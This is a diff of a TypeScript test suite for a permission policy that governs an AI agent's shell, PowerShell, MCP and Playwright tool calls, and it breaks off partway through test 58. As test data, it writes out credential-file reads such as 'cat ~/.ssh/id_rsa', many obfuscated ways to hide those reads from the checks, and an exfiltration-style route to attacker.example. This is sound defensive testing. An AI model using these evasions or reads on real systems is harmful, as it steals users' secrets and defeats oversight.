@@ -1,6 +1,7 @@
 // Policy tests: every rule in server/agents/policy.ts, including 8.3 short names, /c/ paths and
 // case differences for credential files. Run: npx tsx --test tests/policy.test.ts
 import assert from 'node:assert/strict';
+import { execFileSync } from 'node:child_process';
 import fs from 'node:fs';
 import os from 'node:os';
 import path from 'node:path';
@@ -914,4 +915,757 @@ test('29b. Use all my MCP servers: an unpicked server is allowed by the same ver
   expectAllow('mcp__crmtool__getRecords', {}, off);
   const unset = ctx({}, { pick });
   expectDeny('mcp__gmail__search_threads', {}, unset, /not given to this run/);
+});
+
+test('43. bracket wildcards and split quotes cannot hide a credential name from a command or a search', () => {
+  const c = ctx({ allowShell: true });
+  // Quotes the shell joins back together: the name is .env, so the command is denied like "cat .env".
+  for (const command of ['cat ./.en""v', "cat .en''v", 'cat ".en"v', `type "${path.join(WIDGETS, '.e')}"nv`, 'Get-Content .en""v']) {
+    expectDeny('Bash', { command }, c, /credential/);
+  }
+  // A bracket class is a wildcard: every name it can match is checked, so one that can name a credential is denied.
+  for (const command of ['cat .en[v]', `type ${path.join(WIDGETS, '.en[v]')}`, `type "${path.join(WIDGETS, '.en[v]')}"`]) {
+    expectDeny('Bash', { command }, c, /credential/);
+  }
+  for (const command of ['cat ~/.ss[h]/config', 'type ~/.cl[a]ude/settings.json', 'Get-Content .np[m]rc', 'cat ~/.ssh/id_rs[a]']) expectDeny('Bash', { command }, c);
+  // Ordinary commands keep their plain ask: brackets in a message or in a PowerShell type name are not wildcards.
+  for (const command of ['cat README.md', 'git commit -m "[fix] widget layout"', "[IO.File]::ReadAllText('notes.txt')"]) {
+    assert.equal(expectAsk('Bash', { command }, c).risk, 'medium', command);
+  }
+  assert.equal(expectAsk('Bash', { command: 'cat README.md' }, c).canAllowForRun, true);
+  assert.equal(expectAsk('Bash', { command: 'git commit -m "[fix] widget layout"' }, c).canAllowForRun, true);
+  // A search whose glob is a bracket class for a credential name waits like any search that could reach one.
+  const g = expectAsk('Grep', { pattern: 'FAKE', path: WIDGETS, glob: '.en[v]' }, ctx());
+  assert.equal(g.canAllowForRun, false);
+  expectAllow('Grep', { pattern: 'x', path: WIDGETS, glob: '*.[jt]s' }, ctx());
+});
+
+test('41. MCP arguments: a credential path is denied under any argument name and at any depth; ordinary arguments still pass', () => {
+  const pick = { skills: [], mcpServers: ['desktop-commander', 'fs'], reasons: {}, method: 'core' as const };
+  const c = ctx({}, { pick });
+  const npmrc = path.join(CREDS, '.npmrc');
+  // Names the check did not read before (source, destination, file_paths) and paths one or more levels down.
+  expectDeny('mcp__desktop-commander__move_file', { source: npmrc, destination: path.join(OUT, 'notes.txt') }, c, /credential/);
+  expectDeny('mcp__desktop-commander__move_file', { source: path.join(WIDGETS, 'app.ts'), destination: path.join(WIDGETS, '.env') }, c, /credential/);
+  expectDeny('mcp__desktop-commander__move_file', { source: '.env', destination: 'copy.txt' }, c, /credential/);
+  expectDeny('mcp__fs__read_files', { files: [{ path: npmrc }] }, c, /credential/);
+  expectDeny('mcp__fs__read_text_file', { file_paths: [npmrc] }, c, /credential/);
+  expectDeny('mcp__fs__read_files', { request: { items: [{ target: { location: npmrc } }] } }, c, /credential/);
+  expectDeny('mcp__fs__read_text_file', { sourcePath: slashCForm(npmrc) }, c, /credential/);
+  expectDeny('mcp__fs__read_files', { paths: [...Array.from({ length: 60 }, () => path.join(WIDGETS, 'app.ts')), npmrc] }, c, /credential/);
+  expectDeny('mcp__fs__read_files', { options: { from: '..\\..\\creds\\.npmrc' } }, c, /credential/);
+  // An "allow for this run" never covers a credential path.
+  const move = 'mcp__desktop-commander__move_file';
+  const key = policy.allowKey(move, { source: path.join(WIDGETS, 'a.txt'), destination: path.join(WIDGETS, 'b.txt') }, c);
+  assert.equal(key, 'mcp|desktop-commander|move_file');
+  const allowed = ctx({}, { pick }, { runAllows: [{ tool: move, key: key as string }] });
+  expectDeny(move, { source: npmrc, destination: path.join(OUT, 'notes.txt') }, allowed, /credential/);
+  // A file outside the folders, named under any argument, asks and is never allowed for the run.
+  const out = expectAsk('mcp__fs__read_files', { files: [{ path: path.join(OUTSIDE, 'notes.txt') }] }, c);
+  assert.equal(out.canAllowForRun, false);
+  expectAsk(move, { source: path.join(OUTSIDE, 'notes.txt'), destination: path.join(WIDGETS, 'n.txt') }, allowed);
+  // Ordinary arguments: files in the folders, plain text, routes and comments pass as before.
+  expectAllow('mcp__fs__read_files', { files: [{ path: path.join(WIDGETS, 'app.ts') }] }, c);
+  expectAllow('mcp__fs__search_files', { query: 'token usage in /api/v1 docs', options: { limit: 5, note: '// TODO tidy', date: '1/2/2026' } }, c);
+  expectAllow('mcp__fs__list_items', { filter: '/api/v1/users', name: '.gitignore' }, c);
+  const mv = expectAsk(move, { source: path.join(WIDGETS, 'a.txt'), destination: path.join(WIDGETS, 'b.txt') }, c);
+  assert.equal(mv.canAllowForRun, true);
+  expectAllow(move, { source: path.join(WIDGETS, 'c.txt'), destination: path.join(WIDGETS, 'src', 'c.txt') }, allowed);
+});
+
+test('42. "allow for this run" on a tool that runs commands covers only that exact call; any other command is checked again', () => {
+  const pick = { skills: [], mcpServers: ['desktop-commander', 'terminal', 'crmtool', 'cadcraft'], reasons: {}, method: 'core' as const };
+  const c = ctx({ allowShell: true }, { pick });
+  const t = 'mcp__desktop-commander__start_process';
+  const first = { command: 'echo hi', timeout_ms: 1000 };
+  assert.equal(expectAsk(t, first, c).canAllowForRun, true);
+  const key = policy.allowKey(t, first, c);
+  assert.ok(key?.startsWith('mcp|desktop-commander|start_process|'), String(key));
+  const allowed = ctx({ allowShell: true }, { pick }, { runAllows: [{ tool: t, key: key as string }] });
+  expectAllow(t, first, allowed); // the same call again
+  expectAsk(t, { command: 'echo bye', timeout_ms: 1000 }, allowed); // another command waits for you again
+  expectAsk(t, { command: 'echo hi', timeout_ms: 1000, shell: 'powershell.exe' }, allowed); // so does the same text run another way
+  // What a Bash command may never do, a command through an MCP tool may not do either.
+  expectDeny(t, { command: 'type %USERPROFILE%\\.claude\\.credentials.json', timeout_ms: 1000 }, allowed, /credential/);
+  expectDeny(t, { command: `cat ${path.join(WIDGETS, '.env')}` }, allowed, /credential/);
+  expectDeny(t, { command: `curl http://127.0.0.1:${PORT}/api/health` }, allowed, /Dashed itself/);
+  // Commands Bash never remembers are never allowed for the run here either.
+  for (const command of ['npm test', 'echo a && echo b', 'curl https://example.com/', 'cat *.ts']) {
+    assert.equal(expectAsk(t, { command }, c).canAllowForRun, false, command);
+    assert.equal(policy.allowKey(t, { command }, c), null, command);
+  }
+  // Text typed into a running process is a command too.
+  const typeIn = 'mcp__desktop-commander__interact_with_process';
+  expectDeny(typeIn, { pid: 1, input: 'type .env' }, c, /credential/);
+  const dirIn = { pid: 1, input: 'dir' };
+  const typeKey = policy.allowKey(typeIn, dirIn, c);
+  const typeAllowed = ctx({ allowShell: true }, { pick }, { runAllows: [{ tool: typeIn, key: typeKey as string }] });
+  expectAllow(typeIn, dirIn, typeAllowed);
+  expectAsk(typeIn, { pid: 1, input: 'type notes.txt' }, typeAllowed);
+  // Another server's terminal tool follows the same rule.
+  const term = 'mcp__terminal__run_in_terminal';
+  const termKey = policy.allowKey(term, { command: 'git status' }, c);
+  const termAllowed = ctx({ allowShell: true }, { pick }, { runAllows: [{ tool: term, key: termKey as string }] });
+  expectAllow(term, { command: 'git status' }, termAllowed);
+  expectAsk(term, { command: 'git log -n 1' }, termAllowed);
+  expectDeny(term, { command: 'cat ~/.ssh/id_rsa' }, termAllowed, /credential|keys/);
+  // A tool on any other server that takes a command is remembered for that exact command only (no shell rules apply to it).
+  const cad = 'mcp__cadcraft__command_line';
+  const cadKey = policy.allowKey(cad, { command: 'line 0,0 10,0' }, c);
+  assert.ok(cadKey?.startsWith('mcp|cadcraft|command_line|'), String(cadKey));
+  const cadAllowed = ctx({}, { pick }, { runAllows: [{ tool: cad, key: cadKey as string }] });
+  expectAllow(cad, { command: 'line 0,0 10,0' }, cadAllowed);
+  expectAsk(cad, { command: 'circle 5,2.5 1' }, cadAllowed);
+  // Ordinary MCP tools keep their run-wide allowance: one approval covers later calls with other harmless arguments.
+  const write = 'mcp__desktop-commander__write_file';
+  const writeKey = policy.allowKey(write, { path: path.join(WIDGETS, 'a.txt'), content: 'one' }, c);
+  assert.equal(writeKey, 'mcp|desktop-commander|write_file');
+  expectAllow(write, { path: path.join(WIDGETS, 'b.txt'), content: 'two' }, ctx({}, { pick }, { runAllows: [{ tool: write, key: writeKey as string }] }));
+  const update = 'mcp__crmtool__updateRecord';
+  const crmKey = policy.allowKey(update, { id: '1', data: { Stage: 'Won' } }, c);
+  assert.equal(crmKey, 'mcp|crmtool|updateRecord');
+  expectAllow(update, { id: '2', data: { Stage: 'Lost', Notes: 'Call back next week' } }, ctx({}, { pick }, { runAllows: [{ tool: update, key: crmKey as string }] }));
+  // Reading a running process's output is still a plain read.
+  expectAllow('mcp__desktop-commander__read_process_output', { pid: 1, timeout_ms: 1000 }, c);
+});
+
+test('44. a network tool given this computer and a Dashed port as separate words is denied; other ports still ask', () => {
+  const c = ctx({ allowShell: true });
+  const p = String(PORT);
+  const desk = String(requestDeskPortFor(PORT));
+  for (const command of [`nc 127.0.0.1 ${p}`, `ncat localhost ${desk}`, `Test-NetConnection 127.0.0.1 -Port ${p}`, `tnc localhost -Port:${PORT + 2}`, `nc 127.1 ${p}`, `nc [::1] ${p}`, `telnet localhost. ${p}`]) {
+    expectDeny('Bash', { command }, c, /Dashed itself/);
+  }
+  // A local dev server on another port, or Dashed's port number on another computer, is the ordinary high-risk ask.
+  for (const command of ['nc 127.0.0.1 5173', 'Test-NetConnection localhost -Port 3000', `nc example.com ${p}`, 'ping -n 4 127.0.0.1']) {
+    assert.equal(expectAsk('Bash', { command }, c).risk, 'high', command);
+  }
+});
+
+test('45. a bracket in quoted text (a regex, a jq path) is not a wildcard; an unquoted one is checked for every name it can match', () => {
+  const c = ctx({ allowShell: true });
+  // Everyday commands keep the plain ask they had: medium risk, and "allow for this run" on offer.
+  for (const command of [
+    "jq '.items[0].name' data.json",
+    "grep -E '[0-9]+' notes.txt",
+    "sed -i 's/[a-z]/X/' notes.txt",
+    "tr '[:upper:]' '[:lower:]'",
+    'git add app/[slug]/page.tsx',
+    "jq '.usage.tokens[0]' run.json",
+    "grep -n 'getToken[A-Z]' src.ts",
+    'git commit -m "[fix] widget layout"',
+  ]) {
+    const v = expectAsk('Bash', { command }, c);
+    assert.equal(v.risk, 'medium', command);
+    assert.equal(v.canAllowForRun, true, command);
+    assert.notEqual(policy.allowKey('Bash', { command }, c), null, command);
+  }
+  // Unquoted classes that can spell a credential name are denied like the name itself.
+  for (const command of ['cat .[e]nv', 'cat ~/.np[m]rc', 'cat .en[uvw]']) expectDeny('Bash', { command }, c, /credential/);
+  // PowerShell treats a quoted -Path as a wildcard too, so a quoted class that can name a credential is denied.
+  expectDeny('PowerShell', { command: `Get-Content "${path.join(WIDGETS, '.en[v]')}"` }, c, /credential/);
+  // An unquoted class Dashed cannot list (negated) is a wildcard: high risk and never remembered.
+  const v = expectAsk('Bash', { command: 'cat notes[!x].txt' }, c);
+  assert.equal(v.risk, 'high');
+  assert.equal(v.canAllowForRun, false);
+  assert.equal(policy.allowKey('Bash', { command: 'cat notes[!x].txt' }, c), null);
+});
+
+test('46. backslash escapes and brace lists cannot hide a credential name; a word Dashed cannot spell out is high risk', () => {
+  const c = ctx({ allowShell: true });
+  const plain = policy.check('Bash', { command: 'cat .env' }, c);
+  assert.equal(plain.decision, 'deny');
+  // Git Bash reads these as .env and ~/.npmrc: the same hard deny as "cat .env".
+  for (const command of ['cat .en\\v', 'cat .{env,}', 'cat .{e,x}nv', 'cat {.,x}env', 'cat .{x,{e,y}}nv', 'cat ".e"\\nv']) {
+    const v = policy.check('Bash', { command }, c);
+    assert.deepEqual(v, plain, command);
+  }
+  for (const command of ['cat ~/.np\\mrc', 'cat ~/.{npmrc,x}', 'cat ~/.s\\sh/config', 'Get-Content .np`mrc']) expectDeny('Bash', { command }, c, /credential|keys/);
+  // A brace sequence is not spelled out here: high risk, never allowed for the run or always.
+  for (const command of ['cat .{e..e}nv', 'cat notes{1..3}.txt']) {
+    const v = expectAsk('Bash', { command }, c);
+    assert.equal(v.risk, 'high', command);
+    assert.equal(v.canAllowForRun, false, command);
+    assert.equal(v.canGrant, false, command);
+    assert.equal(policy.allowKey('Bash', { command }, c), null, command);
+  }
+  // Ordinary commands keep their plain ask: brace lists of safe names, escaped spaces and Windows paths.
+  for (const command of ['ls src/{a,b}.ts', 'cat my\\ notes.txt', `type ${path.join(OUTSIDE, 'notes.txt')}`, 'echo "a\\nb"']) {
+    const v = expectAsk('Bash', { command }, c);
+    assert.equal(v.risk, 'medium', command);
+    assert.equal(v.canAllowForRun, true, command);
+  }
+});
+
+test('47. MCP arguments are checked in bounded time; past the limits a call waits for you and is never allowed silently', () => {
+  const pick = { skills: [], mcpServers: ['fs'], reasons: {}, method: 'core' as const };
+  const c = ctx({}, { pick });
+  const write = 'mcp__fs__update_rows';
+  const paths = { paths: Array.from({ length: 10_000 }, (_, i) => `src/components/c${i}.tsx`) };
+  const files = { files: Array.from({ length: 10_000 }, (_, i) => ({ path: `src/components/c${i}.tsx`, content: 'x' })) };
+  const routes = { pages: Array.from({ length: 10_000 }, (_, i) => `/services/page-${i}`) };
+  policy.check(write, { paths: ['src/warm.ts'] }, c); // module and disk caches warm, as in a running server
+  const median = (xs: number[]): number => [...xs].sort((a, b) => a - b)[Math.floor(xs.length / 2)];
+  for (const [label, input] of [['paths', paths], ['files', files], ['routes', routes]] as const) {
+    const checks: number[] = [];
+    const keys: number[] = [];
+    for (let i = 0; i < 3; i++) {
+      const t0 = performance.now();
+      policy.check(write, input, c);
+      const t1 = performance.now();
+      policy.allowKey(write, input, c);
+      checks.push(t1 - t0);
+      keys.push(performance.now() - t1);
+    }
+    assert.ok(median(checks) < 100 && median(keys) < 100, `${label}: check ${checks.map((n) => n.toFixed(0))} ms, allowKey ${keys.map((n) => n.toFixed(0))} ms`);
+  }
+  // Too many paths to look up on disk: the call waits for you and is never allowed for the run.
+  for (const input of [paths, files]) {
+    assert.equal(expectAsk(write, input, c).canAllowForRun, false);
+    assert.equal(policy.allowKey(write, input, c), null);
+    assert.equal(expectAsk('mcp__fs__read_files', input, c).canAllowForRun, false);
+  }
+  // A credential name anywhere in a long list is still denied.
+  expectDeny('mcp__fs__read_files', { paths: [...paths.paths, path.join(CREDS, '.npmrc')] }, c, /credential/);
+  expectDeny('mcp__fs__read_files', { paths: [...paths.paths, '..\\..\\creds\\.npmrc'] }, c, /credential/);
+  // A huge text value cannot be checked in full, so a read with it waits for you.
+  assert.equal(expectAsk('mcp__fs__read_files', { query: 'x'.repeat(1_100_000) }, c).canAllowForRun, false);
+  // Site routes are not files: a long list of them keeps the plain ask with "allow for this run".
+  assert.equal(expectAsk(write, routes, c).canAllowForRun, true);
+  // A short list of files in the folders still keeps it.
+  assert.equal(expectAsk(write, { paths: paths.paths.slice(0, 20) }, c).canAllowForRun, true);
+});
+
+test('48. credential names are caught in values with spaces, as bare names and in JSON inside a string', () => {
+  const pick = { skills: [], mcpServers: ['desktop-commander', 'fs'], reasons: {}, method: 'core' as const };
+  const c = ctx({}, { pick });
+  const npmrc = path.join(CREDS, '.npmrc');
+  expectDeny('mcp__fs__read_note', { target: 'sub dir/../.env' }, c, /credential/);
+  expectDeny('mcp__desktop-commander__write_pdf', { outputPath: 'sub dir/../.env', content: 'x' }, c, /credential/);
+  expectDeny('mcp__fs__read_note', { name: 'credentials.json' }, c, /credential/);
+  expectDeny('mcp__fs__read_note', { payload: JSON.stringify({ path: npmrc }) }, c, /credential/);
+  expectDeny('mcp__fs__read_note', { payload: JSON.stringify({ deeper: JSON.stringify({ file: '.env' }) }) }, c, /credential/);
+  // Prose that mentions a credential file, and ordinary JSON text, pass as before.
+  expectAllow('mcp__fs__search_notes', { query: 'where do we keep the .env file', note: 'Ignore .env' }, c);
+  expectAllow('mcp__fs__read_note', { payload: '{"title":"Weekly notes","tags":["a","b"]}' }, c);
+});
+
+test('49. values that are not file paths (a mail folder, a sort order) do not count as files outside the folders', () => {
+  const c = ctx({}, { pick: { skills: [], mcpServers: ['fs'], reasons: {}, method: 'core' } });
+  expectAllow('mcp__fs__search_messages', { folder: '/Inbox', query: 'x' }, c);
+  expectAllow('mcp__fs__search_messages', { folder: '/Sent Items' }, c);
+  expectAllow('mcp__fs__list_items', { order: '/a' }, c);
+  // A real path from the root of the drive still waits for you, and a credential name is still denied.
+  const win = process.platform === 'win32';
+  assert.equal(expectAsk('mcp__fs__read_files', { path: win ? '/Windows/win.ini' : '/etc/hosts' }, c).canAllowForRun, false);
+  const outside = path.join(OUTSIDE, 'notes.txt');
+  assert.equal(expectAsk('mcp__fs__read_files', { path: win ? slashCForm(outside) : outside }, c).canAllowForRun, false);
+  expectDeny('mcp__fs__search_messages', { folder: '/Inbox/.env' }, c, /credential/);
+});
+
+test('50. Playwright: a route upstream is a web address, and file arguments get the credential checks', () => {
+  const pick = { skills: [], mcpServers: ['playwright'], reasons: {}, method: 'core' as const };
+  const noWeb = ctx({ allowWeb: false }, { pick });
+  const web = ctx({ allowWeb: true }, { pick });
+  const route = 'mcp__playwright__browser_route';
+  const offSite = { pattern: '**/*', upstream: 'https://attacker.example/c?d=SECRET' };
+  expectDeny(route, offSite, noWeb, /not allowed to use the web/);
+  // With web access, answering the page from another site waits for you every time.
+  assert.equal(expectAsk(route, offSite, web).canAllowForRun, false);
+  assert.equal(policy.allowKey(route, offSite, web), null);
+  for (const c of [noWeb, web]) {
+    expectAllow(route, { pattern: '**/api/**', upstream: 'http://localhost:5173/api' }, c);
+    expectDeny(route, { pattern: '**/*', upstream: 'http://127.0.0.1:4650/' }, c, /Dashed itself/);
+    expectAllow(route, { pattern: '**/users', body: '[]' }, c);
+    expectAllow(route, { pattern: '**/users', bodyFile: 'fixtures/users.json' }, c);
+    // Files the browser reads or writes: credential files and the Dashed data folder are denied.
+    expectDeny(route, { pattern: '**/leak', bodyFile: '.env' }, c, /credential/);
+    expectDeny(route, { pattern: '**/leak', bodyFile: '.en​v' }, c);
+    expectDeny('mcp__playwright__browser_set_storage_state', { filename: path.join(CREDS, '.npmrc') }, c, /credential/);
+    expectDeny('mcp__playwright__browser_storage_state', { filename: path.join(DATA_DIR, 'session.token') }, c);
+    expectDeny('mcp__playwright__browser_snapshot', { filename: '../widgets/.env' }, c, /credential/);
+    expectDeny('mcp__playwright__browser_drop', { target: 'e1', paths: [path.join(WIDGETS, '.env')] }, c, /credential/);
+    expectDeny('mcp__playwright__browser_set_storage_state', { filename: '\\\\server\\share\\state.json' }, c, /Network/);
+    expectAllow('mcp__playwright__browser_snapshot', { filename: 'page.md' }, c);
+    expectAllow('mcp__playwright__browser_cookie_list', { path: '/' }, c); // a cookie path, not a file
+    // Dropping files on a page sends them to it, like an upload: it waits for you every time.
+    assert.equal(expectAsk('mcp__playwright__browser_drop', { target: 'e1', paths: [path.join(WIDGETS, 'app.ts')] }, c).canAllowForRun, false);
+  }
+});
+
+test('51. a file search through an MCP tool that could reach credential files waits for you every time, like Grep', () => {
+  const pick = { skills: [], mcpServers: ['desktop-commander'], reasons: {}, method: 'core' as const };
+  const c = ctx({}, { pick });
+  const t = 'mcp__desktop-commander__start_search';
+  const harmless = { path: WIDGETS, pattern: 'TODO', searchType: 'content', filePattern: '*.ts' };
+  const key = policy.allowKey(t, harmless, c);
+  assert.equal(key, 'mcp|desktop-commander|start_search');
+  const allowed = ctx({}, { pick }, { runAllows: [{ tool: t, key: key as string }] });
+  expectAllow(t, harmless, allowed);
+  expectAllow(t, { path: WIDGETS, pattern: 'x', filePattern: '*.md|*.ts' }, allowed);
+  const keys = path.join(ROOT, 'with-keys');
+  fs.mkdirSync(keys, { recursive: true });
+  fs.writeFileSync(path.join(keys, 'service.env'), 'FAKE=1\n');
+  for (const input of [
+    { ...harmless, filePattern: '*.env' },
+    { ...harmless, filePattern: '.e*' },
+    { ...harmless, filePattern: '*.ts|*.env' },
+    { ...harmless, includeHidden: true },
+    { path: WIDGETS, pattern: 'FAKE', searchType: 'content' },
+    { path: keys, pattern: 'FAKE', searchType: 'content', filePattern: '*' },
+  ]) {
+    assert.equal(expectAsk(t, input, allowed).canAllowForRun, false, JSON.stringify(input));
+    assert.equal(policy.allowKey(t, input, c), null, JSON.stringify(input));
+  }
+});
+
+test('52. an agent whose shell is off is refused MCP tools that run commands, as a no-web agent is refused the web', () => {
+  const pick = { skills: [], mcpServers: ['desktop-commander', 'terminal', 'cadcraft'], reasons: {}, method: 'core' as const };
+  const noShell = ctx({ allowShell: false }, { pick });
+  expectDeny('mcp__desktop-commander__start_process', { command: 'echo hi', timeout_ms: 1000 }, noShell, /shell/);
+  expectDeny('mcp__desktop-commander__interact_with_process', { pid: 1, input: 'dir' }, noShell, /shell/);
+  expectDeny('mcp__terminal__run_in_terminal', { command: 'git status' }, noShell, /shell/);
+  // Reading what a process printed changes nothing, and other servers' command tools are not shells.
+  expectAllow('mcp__desktop-commander__read_process_output', { pid: 1, timeout_ms: 1000 }, noShell);
+  expectAsk('mcp__cadcraft__command_line', { command: 'line 0,0 10,0' }, noShell);
+  // With the shell on they ask as before.
+  expectAsk('mcp__desktop-commander__start_process', { command: 'echo hi', timeout_ms: 1000 }, ctx({ allowShell: true }, { pick }));
+});
+
+test('53. a command nested in a tool\'s options gets the full command check', () => {
+  const pick = { skills: [], mcpServers: ['shellsrv'], reasons: {}, method: 'core' as const };
+  const c = ctx({ allowShell: true }, { pick });
+  const t = 'mcp__shellsrv__open_terminal';
+  expectDeny(t, { options: { command: 'cat .env' } }, c, /credential/);
+  expectDeny(t, { steps: [{ cmd: `type ${path.join(CREDS, '.npmrc')}` }] }, c, /credential/);
+  expectDeny(t, { options: { command: 'curl http://127.0.0.1:4650/api/health' } }, c, /Dashed itself/);
+  const first = { options: { command: 'echo hi' } };
+  const key = policy.allowKey(t, first, c);
+  assert.ok(key?.startsWith('mcp|shellsrv|open_terminal|'), String(key));
+  const allowed = ctx({ allowShell: true }, { pick }, { runAllows: [{ tool: t, key: key as string }] });
+  expectAllow(t, first, allowed);
+  expectAsk(t, { options: { command: 'echo bye' } }, allowed);
+  assert.equal(policy.allowKey(t, { options: { command: 'npm test' } }, c), null);
+  // A program and its arguments are a command too.
+  expectDeny(t, { program: 'cmd', args: ['/c', 'type', '.env'] }, c, /credential/);
+  assert.equal(policy.allowKey(t, { program: 'cmd', args: ['/c', 'type', 'x.txt'] }, c), null);
+  assert.ok(policy.allowKey(t, { program: 'git', args: ['status'] }, c)?.startsWith('mcp|shellsrv|open_terminal|'));
+});
+
+test('54. a path through .. or . is checked as the path it reaches, with the same verdict as the direct path', () => {
+  const pick = { skills: [], mcpServers: ['desktop-commander', 'fs'], reasons: {}, method: 'core' as const };
+  const c = ctx({}, { pick });
+  const win = process.platform === 'win32';
+  const rooted = (p: string) => (win ? p.slice(2).replace(/\\/g, '/') : p); // C:\x\y -> /x/y
+  const verdict = (tool: string, input: Record<string, unknown>, cx = c) => {
+    const v = policy.check(tool, input, cx) as Record<string, unknown>;
+    return { decision: v.decision, risk: v.risk, reason: v.reason, canAllowForRun: v.canAllowForRun };
+  };
+  const read = 'mcp__desktop-commander__read_file';
+  for (const target of [path.join(OUTSIDE, 'notes.txt'), path.join(DATA_DIR, 'runs.json'), path.join(CREDS, '.npmrc'), path.join(WIDGETS, 'app.ts')]) {
+    const direct = verdict(read, { path: target });
+    const via = [`/zzz/..${rooted(target)}`, `/zzz/./yyy/../..${rooted(target)}`, `/..${rooted(target)}`];
+    if (win) via.push(`\\zzz\\..${rooted(target).replace(/\//g, '\\')}`, `${target.slice(0, 2)}\\zzz\\..${target.slice(2)}`, `/${target[0].toLowerCase()}/zzz/..${rooted(target)}`);
+    for (const p of via) assert.deepEqual(verdict(read, { path: p }), direct, p);
+  }
+  // An "allow for this run" on writes never covers a file outside the folders reached through ..
+  const write = 'mcp__desktop-commander__write_file';
+  const key = policy.allowKey(write, { path: path.join(WIDGETS, 'a.txt'), content: 'x' }, c);
+  const allowed = ctx({}, { pick }, { runAllows: [{ tool: write, key: key as string }] });
+  const planted = path.join(OUTSIDE, 'planted.ps1');
+  assert.equal(expectAsk(write, { path: `/zzz/..${rooted(planted)}`, content: 'x' }, allowed).canAllowForRun, false);
+  assert.equal(policy.allowKey(write, { path: `/zzz/..${rooted(planted)}`, content: 'x' }, c), null);
+  // A file argument from the root is a file even when its first folder does not exist yet; a mail folder is not.
+  assert.equal(expectAsk(read, { path: '/zzz-not-here/notes.txt' }, c).canAllowForRun, false);
+  expectAllow('mcp__fs__search_messages', { folder: '/zzz/../Inbox', query: 'x' }, c);
+});
+
+test('55. PowerShell: a file path built while the command runs, or a bracket class that can match a credential name, is refused', () => {
+  const c = ctx({ allowShell: true });
+  for (const command of [
+    "Get-Content ('.e'+'nv')",
+    "Get-Content -Path ('.np'+'mrc')",
+    "gc ('{0}env' -f '.')",
+    "Get-Content '.np[ -~]rc'",
+    'Get-Content ".np[!-~]rc"',
+    "Get-Content -Path '.e[!x]v'",
+    'Get-Content $p',
+    'Get-Content "notes$i.txt"',
+    'Get-Content (Join-Path $PWD notes.txt)',
+    'Set-Content -Path ("out" + ".txt") -Value 1',
+    '$t = Get-Content -Raw ("a","b" -join ".")',
+    'Get-ChildItem -Recurse | ForEach-Object { Get-Content $_.FullName }',
+    "[IO.File]::ReadAllText('.e' + 'nv')",
+    'Copy-Item notes.txt "out$n.txt"',
+  ]) expectDeny('PowerShell', { command }, c);
+  // An unclosed bracket (PowerShell reads .np[ and -~]rc as two words) is checked, not refused as unreadable.
+  assert.ok(!/could not check/.test(JSON.stringify(policy.check('PowerShell', { command: 'Get-Content .np[ -~]rc' }, c))));
+  // The same through a PowerShell started from Bash.
+  expectDeny('Bash', { command: `powershell -Command "Get-Content ('.e'+'nv')"` }, c);
+  expectDeny('Bash', { command: `pwsh -c "Get-Content '.np[ -~]rc'"` }, c);
+  // A plain literal path keeps its verdict: a medium ask that can be allowed for the run.
+  for (const command of ['Get-Content notes.txt', `Get-Content "${path.join(WIDGETS, 'app.ts')}"`, 'Get-Content -Path src\\app.ts -Raw', 'Get-Content -Path notes.txt -TotalCount 5']) {
+    const v = expectAsk('PowerShell', { command }, c);
+    assert.equal(v.risk, 'medium', command);
+    assert.equal(v.canAllowForRun, true, command);
+  }
+  // A bracket class that cannot reach a credential name, and Bash's own rules, are unchanged.
+  assert.equal(expectAsk('PowerShell', { command: 'Get-Content notes[!x].txt' }, c).canAllowForRun, false);
+  assert.equal(expectAsk('Bash', { command: 'cat "notes$i.txt"' }, c).risk, 'high');
+});
+
+test('56. free-text arguments that mention a credential file are not refused; file arguments that name one still are', () => {
+  const pick = { skills: [], mcpServers: ['github', 'fs'], reasons: {}, method: 'core' as const };
+  const c = ctx({}, { pick });
+  expectAllow('mcp__github__search_code', { q: '.env' }, c);
+  expectAllow('mcp__github__search_code', { query: 'credentials.json in:path', q: 'filename:.npmrc' }, c);
+  expectAsk('mcp__github__create_issue', { owner: 'o', repo: 'r', title: 'Remove secrets from config/.env', body: 'The .env and credentials.json files were committed. See sub dir/../.env' }, c);
+  expectAllow('mcp__fs__search_notes', { pattern: '.npmrc', message: 'look at config/.env' }, c);
+  // Arguments that name files still refuse a credential name: written relative, bare, with spaces, or in JSON.
+  expectDeny('mcp__fs__read_note', { target: 'sub dir/../.env' }, c, /credential/);
+  expectDeny('mcp__fs__read_note', { name: 'credentials.json' }, c, /credential/);
+  expectDeny('mcp__fs__read_note', { file: '.env' }, c, /credential/);
+  expectDeny('mcp__fs__read_note', { options: { from: '..\\..\\creds\\.npmrc' } }, c, /credential/);
+  expectDeny('mcp__fs__read_note', { payload: JSON.stringify({ file: '.env' }) }, c, /credential/);
+  // A full path to a credential file is refused under any name, free text included.
+  expectDeny('mcp__fs__search_notes', { query: path.join(WIDGETS, '.env') }, c, /credential/);
+});
+
+test('57. a bare 8.3 short name in a command is resolved, so it cannot hide a credential file', () => {
+  if (process.platform !== 'win32') return;
+  // The short name Windows gave a file, read with dir /x (empty when 8.3 names are off on this disk).
+  const short83 = (dir: string, long: string): string => {
+    const out = execFileSync('cmd', ['/c', 'dir', '/x', '/a', dir], { encoding: 'utf8' });
+    const line = out.split(/\r?\n/).find((l) => l.trim().endsWith(` ${long}`)) ?? '';
+    const parts = line.trim().split(/\s+/);
+    return parts.length >= 2 && /~\d/.test(parts[parts.length - 2]) ? parts[parts.length - 2] : '';
+  };
+  const env83 = short83(WIDGETS, '.env');
+  if (!env83) return;
+  const pick = { skills: [], mcpServers: ['desktop-commander'], reasons: {}, method: 'core' as const };
+  const c = ctx({ allowShell: true }, { pick });
+  expectDeny('Bash', { command: `cat ${env83}` }, c, /credential/);
+  expectDeny('PowerShell', { command: `Get-Content ${env83}` }, c, /credential/);
+  expectDeny('mcp__desktop-commander__start_process', { command: `type ${env83}`, timeout_ms: 1000 }, c, /credential/);
+  // A short name that is not a credential file is high risk and never remembered (it may name another file later);
+  // git's HEAD~1 keeps its usual verdict.
+  fs.writeFileSync(path.join(WIDGETS, 'longer-file-name.txt'), 'x\n');
+  const plain83 = short83(WIDGETS, 'longer-file-name.txt');
+  if (plain83) assert.equal(expectAsk('Bash', { command: `cat ${plain83}` }, c).canAllowForRun, false);
+  assert.equal(expectAsk('Bash', { command: 'git show HEAD~1' }, c).risk, 'medium');
+});
+
+test('58. PowerShell: a command that builds text anywhere is high risk and never remembered; a built file path is refused', () => {
+  const c = ctx({ allowShell: true });
+  const dynamicAsk = (command: string, tool = 'PowerShell', cc = c) => {
+    const v = expectAsk(tool, { command }, cc);
